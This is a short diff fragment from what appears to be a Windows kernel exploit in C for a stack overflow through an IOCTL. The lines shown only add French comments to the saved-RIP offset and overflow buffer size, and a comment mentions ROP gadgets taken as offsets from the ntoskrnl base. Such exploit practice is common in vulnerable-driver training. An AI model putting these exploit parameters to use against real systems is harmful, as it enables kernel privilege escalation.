@@ -10,8 +10,8 @@
 #include <winternl.h>
 
 #define IOCTL_stack_overs_flow_NON_Gs 0x222003
-#define rop_OFFSET_rip 0x818
-#define BUFF_taille    0xC00
+#define rop_OFFSET_rip 0x818 // offset saved rip
+#define BUFF_taille    0xC00 // debordement 
 
 // Gadgets (offsets depuis base ntoskrnl) par contre ce sont les gadgets adapter que aux context suivant :
 
